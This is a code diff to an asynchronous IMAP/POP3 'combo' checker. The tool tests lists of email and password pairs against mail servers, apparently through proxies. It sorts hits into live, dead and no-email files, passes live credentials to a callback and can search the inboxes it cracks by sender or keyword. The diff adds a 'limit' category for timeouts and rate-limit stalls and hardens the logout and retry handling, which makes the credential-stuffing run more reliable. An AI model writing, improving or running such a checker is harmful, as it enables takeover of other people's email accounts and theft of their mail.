@@ -139,6 +139,7 @@ class FastImapEngine:
         # Output file paths
         self.live_file = os.path.join(self.output_dir, "live.txt")
         self.noemail_file = os.path.join(self.output_dir, "noemail.txt")
+        self.limit_file = os.path.join(self.output_dir, "limit.txt")
         self.die_file = os.path.join(self.output_dir, "die.txt")
         self.unreg_file = os.path.join(self.output_dir, "unreg.txt")
         self.skip_file = os.path.join(self.output_dir, "domain_skipped.txt")
@@ -148,6 +149,7 @@ class FastImapEngine:
         self.checked = 0
         self.live_count = 0
         self.noemail_count = 0
+        self.limit_count = 0
         self.die_count = 0
         self.unreg_count = 0
         self.skipped_count = 0
@@ -443,6 +445,7 @@ class FastImapEngine:
         try:
             connected = False
             retries = 4
+            timed_out = False
             for attempt in range(retries):
                 try:
                     reader, writer = await self._connect_imap(server, port, use_ssl, proxy)
@@ -452,6 +455,7 @@ class FastImapEngine:
                         break
                     raise ConnectionError("Invalid POP3 greeting banner")
                 except OSError as exc:
+                    timed_out = timed_out or isinstance(exc, TimeoutError)
                     if getattr(exc, "errno", None) in (24, 23):
                         self.skipped_count += 1
                         self.checked += 1
@@ -480,6 +484,8 @@ class FastImapEngine:
                         await asyncio.sleep(0.4 * (attempt + 1))
 
             if not connected:
+                if timed_out:
+                    raise TimeoutError()
                 raise ConnectionError("Failed to connect POP3 server")
 
             # Try USER with full email address
@@ -645,6 +651,8 @@ class FastImapEngine:
             except Exception:
                 pass
 
+        except TimeoutError:
+            await self._record_limit(combo)
         except OSError as exc:
             if getattr(exc, "errno", None) in (24, 23):
                 self.skipped_count += 1
@@ -685,6 +693,13 @@ class FastImapEngine:
                 except Exception:
                     pass
 
+    async def _record_limit(self, combo):
+        self.limit_count += 1
+        self.checked += 1
+        await self.write_queue.put(("limit", combo))
+        if self.on_progress:
+            self.on_progress("limit")
+
     async def _check_single_account(self, sem: asyncio.Semaphore, account: Dict[str, str]):
         """Check one account through raw IMAP or POP3."""
         async with sem:
@@ -718,7 +733,8 @@ class FastImapEngine:
                 return
 
             # 3. Check unusable domains
-            if domain in self.unusable_domains:
+            cfg = self._lookup_domain_config(domain)
+            if domain in self.unusable_domains and not cfg:
                 self.skipped_count += 1
                 self.checked += 1
                 await self.write_queue.put(("skip", combo))
@@ -727,7 +743,6 @@ class FastImapEngine:
                 return
 
             # 4. Lookup / Probe config
-            cfg = self._lookup_domain_config(domain)
             if not cfg:
                 cfg = await self._probe_domain_imap(domain)
             if not cfg:
@@ -760,11 +775,7 @@ class FastImapEngine:
                     await asyncio.wait_for(limiter.acquire(), timeout=120)
                     acquired = True
                 except asyncio.TimeoutError:
-                    self.skipped_count += 1
-                    self.checked += 1
-                    await self.write_queue.put(("skip", combo))
-                    if self.on_progress:
-                        self.on_progress("skip")
+                    await self._record_limit(combo)
                     return
             try:
                 # Protocol POP3 direct route
@@ -787,6 +798,7 @@ class FastImapEngine:
         banner = None
         connected = False
         retries = 4
+        timed_out = False
         for attempt in range(retries):
             try:
                 reader, writer = await self._connect_imap(server, port, use_ssl, proxy)
@@ -808,6 +820,7 @@ class FastImapEngine:
                 connected = True
                 break
             except OSError as exc:
+                timed_out = timed_out or isinstance(exc, TimeoutError)
                 if getattr(exc, "errno", None) in (24, 23):
                     # EMFILE/ENFILE — our own fd exhaustion, not the server.
                     # Skipping keeps the account out of die.txt so it can be
@@ -851,6 +864,9 @@ class FastImapEngine:
                 else:
                     raise ConnectionError("Invalid fallback greeting")
             except OSError as exc:
+                if timed_out or isinstance(exc, TimeoutError):
+                    await self._record_limit(combo)
+                    return
                 # EMFILE/ENFILE: our own fd table, not the account. Never
                 # classify as die — a live account would be lost forever.
                 if getattr(exc, "errno", None) not in (24, 23):
@@ -867,6 +883,9 @@ class FastImapEngine:
                         self.on_progress("skip")
                 return
             except Exception:
+                if timed_out:
+                    await self._record_limit(combo)
+                    return
                 self.die_count += 1
                 self.checked += 1
                 await self.write_queue.put(("die", combo))
@@ -911,8 +930,11 @@ class FastImapEngine:
                 await self.write_queue.put(("die", combo))
                 if self.on_progress:
                     self.on_progress("die")
-                writer.write(b"A9 LOGOUT\r\n")
-                await self._drain(writer)
+                try:
+                    writer.write(b"A9 LOGOUT\r\n")
+                    await self._drain(writer)
+                except Exception:
+                    pass
                 return
 
             # LIVE account!
@@ -926,8 +948,11 @@ class FastImapEngine:
                     self.on_live({"account": email_addr, "password": password, "email_count": 0, "emails": []})
                 if self.on_progress:
                     self.on_progress("live")
-                writer.write(b"A9 LOGOUT\r\n")
-                await self._drain(writer)
+                try:
+                    writer.write(b"A9 LOGOUT\r\n")
+                    await self._drain(writer)
+                except Exception:
+                    pass
                 return
 
             # Search requested: SELECT INBOX
@@ -950,8 +975,11 @@ class FastImapEngine:
                 await self.write_queue.put(("noemail", combo))
                 if self.on_progress:
                     self.on_progress("noemail")
-                writer.write(b"A9 LOGOUT\r\n")
-                await self._drain(writer)
+                try:
+                    writer.write(b"A9 LOGOUT\r\n")
+                    await self._drain(writer)
+                except Exception:
+                    pass
                 return
 
             # Search by sender / keyword
@@ -1055,9 +1083,14 @@ class FastImapEngine:
                 if self.on_progress:
                     self.on_progress("noemail")
 
-            writer.write(b"A9 LOGOUT\r\n")
-            await self._drain(writer)
+            try:
+                writer.write(b"A9 LOGOUT\r\n")
+                await self._drain(writer)
+            except Exception:
+                pass
 
+        except TimeoutError:
+            await self._record_limit(combo)
         except Exception:
             if is_live:
                 self.noemail_count += 1
@@ -1090,6 +1123,7 @@ class FastImapEngine:
         buffers: Dict[str, List[str]] = {
             "live": [],
             "noemail": [],
+            "limit": [],
             "die": [],
             "unreg": [],
             "skip": [],
@@ -1098,6 +1132,7 @@ class FastImapEngine:
         file_map = {
             "live": self.live_file,
             "noemail": self.noemail_file,
+            "limit": self.limit_file,
             "die": self.die_file,
             "unreg": self.unreg_file,
             "skip": self.skip_file,
@@ -1193,6 +1228,7 @@ class FastImapEngine:
                     f"\r\033[K[\033[96m{self.checked:,}/{self.total:,}\033[0m | \033[92m{pct:5.1f}%\033[0m] "
                     f"[\033[93m{speed:6.1f} req/s\033[0m] "
                     f"Live: \033[92m{self.live_count:,}\033[0m | "
+                    f"Limit: {self.limit_count:,} | "
                     f"Die: \033[91m{self.die_count:,}\033[0m | "
                     f"NoEmail: \033[94m{self.noemail_count:,}\033[0m | "
                     f"Unreg: \033[33m{self.unreg_count:,}\033[0m | "
@@ -1211,6 +1247,7 @@ class FastImapEngine:
                 f"\r\033[K[\033[92mCOMPLETE\033[0m] Checked \033[96m{self.checked:,}\033[0m in \033[92m{t_total:.2f}s\033[0m "
                 f"(\033[93m{speed:.1f} req/s\033[0m)\n"
                 f"  [+] Live: {self.live_count:,}\n"
+                f"  [!] Limit: {self.limit_count:,}\n"
                 f"  [-] Die: {self.die_count:,}\n"
                 f"  [o] NoEmail: {self.noemail_count:,}\n"
                 f"  [?] Unreg: {self.unreg_count:,}\n"
